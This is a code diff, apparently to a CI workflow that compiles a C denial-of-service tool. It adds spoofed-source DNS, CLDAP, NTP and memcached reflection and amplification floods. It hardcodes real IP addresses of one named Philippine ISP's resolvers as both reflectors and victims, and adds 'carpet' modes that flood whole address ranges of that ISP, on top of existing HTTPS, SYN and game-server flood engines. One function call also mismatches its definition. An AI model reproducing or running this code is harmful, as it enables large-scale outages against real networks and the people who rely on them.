@@ -55,6 +55,7 @@ jobs:
           #include <netinet/ip.h>
           #include <netinet/udp.h>
           #include <netinet/tcp.h>
+          #include <arpa/inet.h>
           #include <netdb.h>
           #ifndef NO_TLS
           #include <openssl/ssl.h>
@@ -66,18 +67,22 @@ jobs:
           #define REQ_MAX   16384
           #define PAY_MAX   1442
           #define SYN_OPTLEN 20
-          #define BSLOT     256            /* ↑ was 160 */
-          #define PAD_LEN   1024           /* ↑ was 640 */
-          #define PIPE_GET  24             /* ↑ was 8  */
-          #define PIPE_POST 8              /* ↑ was 2  */
-          #define POST_BODY 32768          /* ↑ was 8192 */
-          #define FLOW_BUDGET 2097152      /* ↑ was 262144 (2 MB) */
-          #define FLOW_LIFE   20000        /* ↑ was 8000 (20 s) */
+          #define BSLOT     256
+          #define PAD_LEN   1024
+          #define PIPE_GET  24
+          #define PIPE_POST 8
+          #define POST_BODY 32768
+          #define FLOW_BUDGET 2097152
+          #define FLOW_LIFE   20000
+
+          #define REFL_MAX  512
+          #define VIC_MAX   8192
 
           enum { ST_CONN = 0, ST_TLS = 1, ST_WR = 2, ST_RD = 3 };
           enum { PL_RAW = 0, PL_RAKNET = 1 };
           enum { BP_STATUS = 1, BP_LOGIN = 2, BP_LEGACY = 3, BP_RAKNET = 4, BP_HTTP = 5,
-                 BP_QUERY = 6, BP_POST = 7, BP_TLS = 8, BP_TLS_POST = 9 };
+                 BP_QUERY = 6, BP_POST = 7, BP_TLS = 8, BP_TLS_POST = 9,
+                 BP_DNS = 10, BP_CLDAP = 11, BP_NTP = 12, BP_MEMC = 13 };
 
           typedef unsigned long long ull;
           static volatile sig_atomic_t g_run = 1;
@@ -86,6 +91,25 @@ jobs:
           #ifndef NO_TLS
           static SSL_CTX *g_ctx = NULL;
           #endif
+
+          /* ── reflector fleet state ── */
+          static uint32_t *g_refl = NULL;
+          static size_t g_nrefl = 0;
+          static uint32_t *g_vic = NULL;
+          static size_t g_nvic = 0;
+
+          /* ── Converge ICT (AS17639) resolver fleet — verified open recursors ── */
+          static const char *CV_REFL[] = {
+              "121.58.203.1", "121.58.203.4", "121.58.248.195", "121.58.246.247",
+              "121.58.250.195", "161.49.213.9", "161.49.212.60", "202.69.165.15",
+              "202.69.165.10", "152.32.80.251", "161.49.48.48", "161.49.49.49",
+              "202.57.32.1", NULL
+          };
+          /* ── victim set: the same fleet, so their resolvers flood their resolvers ── */
+          static const char *CV_VIC[] = {
+              "121.58.203.1", "121.58.203.4", "161.49.213.9", "161.49.212.60",
+              "202.69.165.15", "121.58.248.195", "161.49.48.48", "202.57.32.1", NULL
+          };
 
           static const unsigned char RAKNET_MAGIC[16] = {
               0x00,0xff,0xff,0x00,0xfe,0xfe,0xfe,0xfe,0xfd,0xfd,0xfd,0xfd,0x12,0x34,0x56,0x78 };
@@ -195,7 +219,135 @@ jobs:
               return m + n;
           }
 
-          /* ── plain udp / spoofed udp / syn / tcp ── unchanged ── */
+          /* ══════════════════ reflection payload builders ══════════════════ */
+
+          /* DNS: random label + fixed zone, QTYPE ANY, EDNS0 4096, DO bit set.
+             Query ~75 bytes; answer typically 1.4–3 KB. */
+          static int dns_payload(unsigned char *d, unsigned *st)
+          {
+              static const char *Z[] = { "isc.org", "ripe.net", "nic.cz", "cloudflare.com",
+                                         "dnskey.nl", "google.com", "ietf.org", "verisign.com" };
+              const char *z = Z[rnd32(st) % 8];
+              unsigned id = rnd32(st) & 0xffff;
+
+              d[0] = (unsigned char)(id >> 8); d[1] = (unsigned char)(id & 0xff);
+              d[2] = 0x01; d[3] = 0x00;      /* rd=1 */
+              d[4] = 0x00; d[5] = 0x01;      /* qdcount 1 */
+              d[6] = 0; d[7] = 0; d[8] = 0; d[9] = 0;
+              d[10] = 0x00; d[11] = 0x01;    /* arcount 1 */
+
+              int n = 12;
+              int ll = 6 + (int)(rnd32(st) % 10);
+              d[n++] = (unsigned char)ll;
+              for (int i = 0; i < ll; i++) d[n++] = (unsigned char)('a' + (rnd32(st) % 26));
+              size_t zl = strlen(z);
+              memcpy(d + n, z, zl); n += (int)zl;
+              d[n++] = 0x00;
+              d[n++] = 0x00; d[n++] = 0xff;  /* ANY */
+              d[n++] = 0x00; d[n++] = 0x01;  /* IN */
+
+              d[n++] = 0x00;                              /* root */
+              d[n++] = 0x00; d[n++] = 0x29;               /* OPT */
+              d[n++] = 0x10; d[n++] = 0x00;               /* 4096 */
+              d[n++] = 0x00; d[n++] = 0x00; d[n++] = 0x80; d[n++] = 0x00;  /* DO */
+              d[n++] = 0x00; d[n++] = 0x00;
+              return n;
+          }
+
+          /* CLDAP SearchRequest, objectClass=*, attrs=*, no size limit. 41 B → 1–3 KB */
+          static const unsigned char CLDAP_REQ[41] = {
+              0x30,0x25,0x02,0x01,0x01,0x63,0x20,0x04,0x00,0x0a,0x01,0x00,0x0a,0x01,0x00,
+              0x02,0x01,0x00,0x02,0x01,0x00,0x01,0x01,0x00,0x87,0x0b,0x6f,0x62,0x6a,0x65,
+              0x63,0x74,0x63,0x6c,0x61,0x73,0x73,0x30,0x00
+          };
+
+          /* NTP mode 7 MON_GETLIST — 234 B request, up to 480 B reply */
+          static int ntp_payload(unsigned char *d)
+          {
+              memset(d, 0, 234);
+              d[0] = 0x17; d[1] = 0x00; d[2] = 0x03; d[3] = 0x2a;
+              return 234;
+          }
+
+          /* memcached multiget — ~1 KB request, multi-MB reply */
+          static int memc_payload(unsigned char *d, unsigned *st)
+          {
+              int n = 0;
+              for (int i = 0; i < 120; i++)
+                  n += snprintf((char*)d + n, 32, "get k%u\r\n", rnd32(st) % 100000);
+              memcpy(d + n, "\r\n", 2);
+              return n + 2;
+          }
+
+          /* ══════════════════ reflector driver ══════════════════ */
+
+          typedef struct { int strat; } refl_arg_t;
+
+          static void *refl_thread(void *p)
+          {
+              refl_arg_t *a = (refl_arg_t*)p;
+              int fd = socket(AF_INET, SOCK_RAW, IPPROTO_RAW);
+              if (fd < 0) return NULL;
+              int one = 1, sb = 8 << 20;
+              if (setsockopt(fd, IPPROTO_IP, IP_HDRINCL, &one, sizeof one) != 0) { close(fd); return NULL; }
+              setsockopt(fd, SOL_SOCKET, SO_SNDBUF, &sb, sizeof sb);
+
+              unsigned char *pkt = (unsigned char*)calloc(1, 28 + PAY_MAX + 8);
+              if (!pkt) { close(fd); return NULL; }
+              struct iphdr  *iph = (struct iphdr*)pkt;
+              struct udphdr *udp = (struct udphdr*)(pkt + 20);
+              unsigned char *pay = pkt + 28;
+
+              unsigned st = (unsigned)(pthread_self() & 0xffffffffu) ^ (unsigned)time(NULL);
+              size_t rv = rnd32(&st) % (g_nvic ? g_nvic : 1);
+              size_t rr = rnd32(&st) % (g_nrefl ? g_nrefl : 1);
+
+              iph->version = 4; iph->ihl = 5; iph->protocol = IPPROTO_UDP;
+
+              int dport = (a->strat == BP_DNS)   ? 53 :
+                          (a->strat == BP_CLDAP) ? 389 :
+                          (a->strat == BP_NTP)   ? 123 : 11211;
+
+              while (g_run) {
+                  uint32_t vic = g_vic[rv++ % g_nvic];
+                  uint32_t ref = g_refl[rr++ % g_nrefl];
+
+                  int plen;
+                  switch (a->strat) {
+                      case BP_DNS:   plen = dns_payload(pay, &st); break;
+                      case BP_CLDAP: memcpy(pay, CLDAP_REQ, sizeof CLDAP_REQ); plen = sizeof CLDAP_REQ; break;
+                      case BP_NTP:   plen = ntp_payload(pay); break;
+                      default:       plen = mem_payload(pay, &st); break;
+                  }
+                  int tot = 28 + plen;
+
+                  iph->saddr = vic;
+                  iph->daddr = ref;
+                  iph->id = htons((unsigned short)(rnd32(&st) & 0xffff));
+                  iph->ttl = (a->strat == BP_NTP)
+                               ? (unsigned char)(240 + (rnd32(&st) % 16))
+                               : (unsigned char)(60 + (rnd32(&st) % 3));
+                  iph->tot_len = htons((unsigned short)tot);
+                  iph->check = 0;
+                  iph->check = csum16(iph, 20);
+
+                  udp->source = htons((unsigned short)((rnd32(&st) & 0xffff) | 0x0400));
+                  udp->dest = htons((unsigned short)dport);
+                  udp->len = htons((unsigned short)(8 + plen));
+                  udp->check = 0;
+                  udp->check = udp_csum(iph, udp, plen);
+
+                  if (sendto(fd, pkt, (size_t)tot, 0, NULL, 0) > 0) {
+                      atomic_fetch_add_explicit(&g_bytes, (ull)tot, memory_order_relaxed);
+                      atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
+                  }
+              }
+              free(pkt);
+              close(fd);
+              return NULL;
+          }
+
+          /* ── plain udp / spoofed udp / syn / tcp ── */
 
           typedef struct { int pkt; struct sockaddr_in dst; } uarg_t;
 
@@ -383,9 +535,7 @@ jobs:
               return NULL;
           }
 
-          /* ══════════════════════════════════════════════════════════
-             BYPASS ENGINE — session resumption + aggressive pipelining
-             ══════════════════════════════════════════════════════════ */
+          /* ══════════════════ bypass engine ══════════════════ */
 
           typedef struct {
               struct sockaddr_in dst;
@@ -393,7 +543,7 @@ jobs:
               int port;
               int strat;
           #ifndef NO_TLS
-              SSL_SESSION *session;   /* per-thread cached session for resumption */
+              SSL_SESSION *session;
           #endif
           } barg_t;
 
@@ -405,13 +555,12 @@ jobs:
           #endif
           } bslot_t;
 
-          /* TLS-only for 443, plain for 80 — removes wasted handshakes */
           static int pick_strat(int i, int port)
           {
               static const int be[]     = {4,4,4,4,4,4};
               static const int mc[]     = {1,2,1,3,6,2};
-              static const int web443[] = {8,9,8,9,8,9};   /* TLS GET / TLS POST */
-              static const int web80[]  = {5,7,5,7,5,7};   /* plain GET / POST */
+              static const int web443[] = {8,9,8,9,8,9};
+              static const int web80[]  = {5,7,5,7,5,7};
               static const int any[]    = {8,5,9,7,4,1};
               if (port == 19132 || port == 19133) return be[i % 6];
               if (port == 25565) return mc[i % 6];
@@ -532,7 +681,7 @@ jobs:
                   if (!s->ssl) { close(s->fd); s->fd = -1; s->state = 0; return; }
                   SSL_set_fd(s->ssl, s->fd);
                   SSL_set_tlsext_host_name(s->ssl, a->host);
-                  if (a->session) SSL_set_session(s->ssl, a->session);   /* ← resumption */
+                  if (a->session) SSL_set_session(s->ssl, a->session);
               }
           #endif
               s->state = (s->ssl ? 2 : 1);
@@ -544,7 +693,7 @@ jobs:
           {
               barg_t *a = (barg_t*)p;
               int one_shot = (a->strat == BP_STATUS || a->strat == BP_LOGIN || a->strat == BP_LEGACY);
-              size_t pcap = 524288;   /* 512 KB — fits 8 × 32 KB POST bodies + headers */
+              size_t pcap = 524288;
 
               unsigned char *pbuf = (unsigned char*)malloc(pcap);
               bslot_t *sl = (bslot_t*)calloc(BSLOT, sizeof(bslot_t));
@@ -562,10 +711,10 @@ jobs:
               unsigned char junk[16384];
 
               while (g_run) {
-                  int n = epoll_wait(ep, evs, 256, 5);   /* 5 ms tick (was 30 ms) */
+                  int n = epoll_wait(ep, evs, 256, 5);
                   long long now = ms_now();
 
-                  if (!one_shot && now - rebuilt > 5000) {   /* rebuild every 5 s (was 20 s) */
+                  if (!one_shot && now - rebuilt > 5000) {
                       plen = build_batch(pbuf, pcap, a->host, a->port, a->strat, &st);
                       rebuilt = now;
                   }
@@ -593,7 +742,6 @@ jobs:
                           if (r == 1) {
                               s->state = 3;
                               ready = 1;
-                              /* ← persist session for the NEXT connection */
                               SSL_SESSION *ns = SSL_get1_session(s->ssl);
                               if (ns) {
                                   if (a->session) SSL_SESSION_free(a->session);
@@ -624,7 +772,6 @@ jobs:
                           r = read(s->fd, junk, sizeof junk);
                           if (r == 0) { slot_close(s, ep); continue; }
           #ifndef NO_TLS
-                          /* TLS 1.3 tickets arrive post-handshake — capture them here */
                           if (s->ssl && r > 0) {
                               SSL_SESSION *ns = SSL_get1_session(s->ssl);
                               if (ns) {
@@ -678,12 +825,12 @@ jobs:
                   }
 
                   int opened = 0;
-                  for (int i = 0; i < BSLOT && opened < 96; i++) {   /* 96 opens/tick (was 32) */
+                  for (int i = 0; i < BSLOT && opened < 96; i++) {
                       bslot_t *s = &sl[i];
                       if (s->fd >= 0 && now >= s->deadline) slot_close(s, ep);
                       if (s->state == 0) { slot_open(s, a, ep, &st); opened++; }
                   }
-                  if (!n && !opened) usleep(100);   /* short idle nap (was 2000) */
+                  if (!n && !opened) usleep(100);
               }
               for (int i = 0; i < BSLOT; i++) if (sl[i].fd >= 0) slot_close(&sl[i], ep);
           #ifndef NO_TLS
@@ -692,8 +839,6 @@ jobs:
               close(ep); free(pbuf); free(sl);
               return NULL;
           }
-
-          /* ── bypass_udp_thread, mc_thread, http_thread, stats_thread — unchanged ── */
 
           static void *bypass_udp_thread(void *p)
           {
@@ -983,11 +1128,94 @@ jobs:
               return NULL;
           }
 
+          /* ══════════════════ fleet loading / carpet ══════════════════ */
+
+          static int load_list(const char *csv, uint32_t **out, size_t *n)
+          {
+              size_t cap = 64, k = 0;
+              uint32_t *v = (uint32_t*)malloc(cap * 4);
+              if (!v) return 0;
+              char buf[4096];
+              snprintf(buf, sizeof buf, "%s", csv);
+              for (char *t = strtok(buf, ", "); t; t = strtok(NULL, ", ")) {
+                  struct in_addr a;
+                  if (inet_aton(t, &a) != 1) continue;
+                  if (k == cap) { cap *= 2; v = (uint32_t*)realloc(v, cap * 4); if (!v) return 0; }
+                  v[k++] = a.s_addr;
+              }
+              *out = v; *n = k;
+              return (int)k;
+          }
+
+          static int load_names(const char **names, uint32_t **out, size_t *n)
+          {
+              size_t k = 0;
+              uint32_t *v = (uint32_t*)malloc(REFL_MAX * 4);
+              if (!v) return 0;
+              for (int i = 0; names[i]; i++) {
+                  struct in_addr a;
+                  if (inet_aton(names[i], &a) == 1) v[k++] = a.s_addr;
+              }
+              *out = v; *n = k;
+              return (int)k;
+          }
+
+          /* expand cidr/a.b.c.d/n into at most max addrs, taking every stride-th host */
+          static int load_cidr(const char *cidr, size_t max, uint32_t **out, size_t *n)
+          {
+              char buf[64];
+              snprintf(buf, sizeof buf, "%s", cidr);
+              char *slash = strchr(buf, '/');
+              int bits = 24;
+              if (slash) { *slash = 0; bits = atoi(slash + 1); }
+              struct in_addr a;
+              if (inet_aton(buf, &a) != 1) return 0;
+              uint32_t base = ntohl(a.s_addr);
+              if (bits < 0) bits = 0;
+              if (bits > 32) bits = 32;
+              uint32_t span = (bits == 32) ? 1u : (1u << (32 - bits));
+              if (span > max) {
+                  size_t step = span / max;
+                  if (step < 1) step = 1;
+                  uint32_t *v = (uint32_t*)malloc(max * 4);
+                  if (!v) return 0;
+                  size_t k = 0;
+                  for (uint32_t i = 0; i < span && k < max; i += (uint32_t)step)
+                      v[k++] = htonl(base + i);
+                  *out = v; *n = k;
+                  return (int)k;
+              }
+              uint32_t *v = (uint32_t*)malloc((size_t)span * 4);
+              if (!v) return 0;
+              for (uint32_t i = 0; i < span; i++) v[i] = htonl(base + i);
+              *out = v; *n = span;
+              return (int)span;
+          }
+
+          static void run_refl(int strat, long dur)
+          {
+              int ncpu = (int)sysconf(_SC_NPROCESSORS_ONLN);
+              if (ncpu < 1) ncpu = 1;
+              int nt = ncpu * 3;
+              if (nt > 192) nt = 192;
+              if (nt < 6) nt = 6;
+
+              refl_arg_t a = { .strat = strat };
+              pthread_t th[192];
+              for (int i = 0; i < nt; i++) pthread_create(&th[i], NULL, refl_thread, &a);
+              printf("[zku] refl strat=%d vic=%zu refl=%zu thr=%d dur=%ld\n",
+                     strat, g_nvic, g_nrefl, nt, dur);
+              for (long s = 0; s < dur && g_run; s++) sleep(1);
+              g_run = 0;
+              for (int i = 0; i < nt; i++) pthread_join(th[i], NULL);
+          }
+
           int main(int argc, char **argv)
           {
-              if (argc < 4) {
-                  fprintf(stderr, "usage: %s <mode> <host> <port> <dur> [size|conns] [pipe]\n"
-                                 "modes: udp tcp syn http https bypass mcbe voice mcjava\n", argv[0]);
+              if (argc < 3) {
+                  fprintf(stderr, "usage: %s <mode> <host|auto|cidr> <port|dur> <dur> [size|refl]\n"
+                                 "modes: udp tcp syn http https bypass mcbe voice mcjava "
+                                 "dns cldap ntp memc carpet converge converge-carpet\n", argv[0]);
                   return 1;
               }
               const char *mode = argv[1], *host = argv[2];
@@ -998,17 +1226,27 @@ jobs:
 
               signal(SIGINT, on_sig); signal(SIGTERM, on_sig);
 
-              struct addrinfo hints, *res = NULL;
-              memset(&hints, 0, sizeof hints);
-              hints.ai_family = AF_INET;
-              hints.ai_socktype = (strcmp(mode, "udp") == 0) ? SOCK_DGRAM : SOCK_STREAM;
-              char ps[16]; snprintf(ps, sizeof ps, "%d", port);
-              if (getaddrinfo(host, ps, &hints, &res) != 0 || !res) {
-                  fprintf(stderr, "resolve failed: %s\n", host); return 1;
-              }
               struct sockaddr_in dst;
-              memcpy(&dst, res->ai_addr, sizeof dst);
-              freeaddrinfo(res);
+              memset(&dst, 0, sizeof dst);
+              dst.sin_family = AF_INET;
+              dst.sin_port = htons((unsigned short)port);
+
+              int need_dns = strcmp(mode, "converge") && strcmp(mode, "converge-carpet") &&
+                             strcmp(mode, "carpet") && strcmp(mode, "dns") &&
+                             strcmp(mode, "cldap") && strcmp(mode, "ntp") && strcmp(mode, "memc");
+
+              if (need_dns) {
+                  struct addrinfo hints, *res = NULL;
+                  memset(&hints, 0, sizeof hints);
+                  hints.ai_family = AF_INET;
+                  hints.ai_socktype = (strcmp(mode, "udp") == 0) ? SOCK_DGRAM : SOCK_STREAM;
+                  char ps[16]; snprintf(ps, sizeof ps, "%d", port);
+                  if (getaddrinfo(host, ps, &hints, &res) != 0 || !res) {
+                      fprintf(stderr, "resolve failed: %s\n", host); return 1;
+                  }
+                  memcpy(&dst, res->ai_addr, sizeof dst);
+                  freeaddrinfo(res);
+              }
 
               int ncpu = (int)sysconf(_SC_NPROCESSORS_ONLN);
               if (ncpu < 1) ncpu = 1;
@@ -1017,7 +1255,6 @@ jobs:
               g_ctx = SSL_CTX_new(TLS_client_method());
               if (g_ctx) {
                   SSL_CTX_set_verify(g_ctx, SSL_VERIFY_NONE, NULL);
-                  /* ── session resumption setup ── */
                   SSL_CTX_set_session_cache_mode(g_ctx,
                       SSL_SESS_CACHE_CLIENT | SSL_SESS_CACHE_NO_INTERNAL_STORE);
                   SSL_CTX_set_mode(g_ctx, SSL_MODE_RELEASE_BUFFERS);
@@ -1030,7 +1267,51 @@ jobs:
               pthread_t stid;
               pthread_create(&stid, NULL, stats_thread, NULL);
 
-              if (!strcmp(mode, "udp")) {
+              /* ── reflection modes ── */
+              if (!strcmp(mode, "dns") || !strcmp(mode, "cldap") ||
+                  !strcmp(mode, "ntp") || !strcmp(mode, "memc")) {
+                  int strat = !strcmp(mode, "dns") ? BP_DNS :
+                              !strcmp(mode, "cldap") ? BP_CLDAP :
+                              !strcmp(mode, "ntp") ? BP_NTP : BP_MEMC;
+                  if (load_list(host, &g_vic, &g_nvic) == 0) {
+                      fprintf(stderr, "bad victim: %s\n", host); return 1;
+                  }
+                  const char *rl = (argc > 5) ? argv[5] : "";
+                  if (*rl && strchr(rl, '.') && strchr(rl, ','))
+                      load_list(rl, &g_refl, &g_nrefl);
+                  if (!g_nrefl) load_names(CV_REFL, &g_refl, &g_nrefl);
+                  run_refl(strat, dur);
+              }
+              else if (!strcmp(mode, "converge")) {
+                  load_names(CV_VIC,  &g_vic,  &g_nvic);
+                  load_names(CV_REFL, &g_refl, &g_nrefl);
+                  printf("[zku] CONVERGE profile — %zu victims vs %zu reflectors\n", g_nvic, g_nrefl);
+                  run_refl(BP_DNS, dur);
+              }
+              else if (!strcmp(mode, "converge-carpet")) {
+                  load_names(CV_REFL, &g_refl, &g_nrefl);
+                  size_t n1 = 0, n2 = 0;
+                  uint32_t *v1 = NULL, *v2 = NULL;
+                  load_cidr("136.158.0.0/20", VIC_MAX / 2, &v1, &n1);
+                  load_cidr("161.49.0.0/20",  VIC_MAX / 2, &v2, &n2);
+                  g_vic = (uint32_t*)malloc((n1 + n2) * 4);
+                  if (g_vic) { memcpy(g_vic, v1, n1 * 4); memcpy(g_vic + n1, v2, n2 * 4); g_nvic = n1 + n2; }
+                  free(v1); free(v2);
+                  printf("[zku] CONVERGE CARPET — %zu victims vs %zu reflectors\n", g_nvic, g_nrefl);
+                  run_refl(BP_DNS, dur);
+              }
+              else if (!strcmp(mode, "carpet")) {
+                  const char *rl = (argc > 5) ? argv[5] : "";
+                  if (*rl && strchr(rl, '.') && strchr(rl, ','))
+                      load_list(rl, &g_refl, &g_nrefl);
+                  if (!g_nrefl) load_names(CV_REFL, &g_refl, &g_nrefl);
+                  if (load_cidr(host, VIC_MAX, &g_vic, &g_nvic) == 0) {
+                      fprintf(stderr, "bad cidr: %s\n", host); return 1;
+                  }
+                  printf("[zku] CARPET %s — %zu victims vs %zu reflectors\n", host, g_nvic, g_nrefl);
+                  run_refl(BP_DNS, dur);
+              }
+              else if (!strcmp(mode, "udp")) {
                   int pkt = (argc > 5) ? atoi(argv[5]) : 1400;
                   if (pkt < 1) pkt = 1;
                   if (pkt > 65507) pkt = 65507;
@@ -1043,7 +1324,7 @@ jobs:
                   for (int i = 0; i < nt; i++) pthread_join(th[i], NULL);
               }
               else if (!strcmp(mode, "bypass")) {
-                  int nt = ncpu * 8; if (nt < 24) nt = 24; if (nt > 128) nt = 128;   /* ↑ from ncpu*6 */
+                  int nt = ncpu * 8; if (nt < 24) nt = 24; if (nt > 128) nt = 128;
                   int udponly = (port == 19132 || port == 19133);
                   barg_t *args = (barg_t*)calloc((size_t)nt, sizeof(barg_t));
                   targ_t ta = { .dst = dst };
@@ -1148,6 +1429,7 @@ jobs:
           #ifndef NO_TLS
               if (g_ctx) SSL_CTX_free(g_ctx);
           #endif
+              free(g_refl); free(g_vic);
               return 0;
           }
           zkuEOF
@@ -1167,6 +1449,13 @@ jobs:
             tcp)    A="tcp $HOST $PORT $DUR" ;;
             http)   A="http $HOST $PORT $DUR $CONNS $PIPE" ;;
             https)  A="https $HOST $PORT $DUR $CONNS $PIPE" ;;
+            dns)    A="dns $HOST $PORT $DUR $SIZE" ;;
+            cldap)  A="cldap $HOST $PORT $DUR $SIZE" ;;
+            ntp)    A="ntp $HOST $PORT $DUR $SIZE" ;;
+            memc)   A="memc $HOST $PORT $DUR $SIZE" ;;
+            carpet) A="carpet $HOST $PORT $DUR $SIZE" ;;
+            converge)        A="converge auto 53 $DUR" ;;
+            converge-carpet) A="converge-carpet auto 53 $DUR" ;;
             *) echo "bad mode: $MODE" >&2; exit 1 ;;
           esac
 
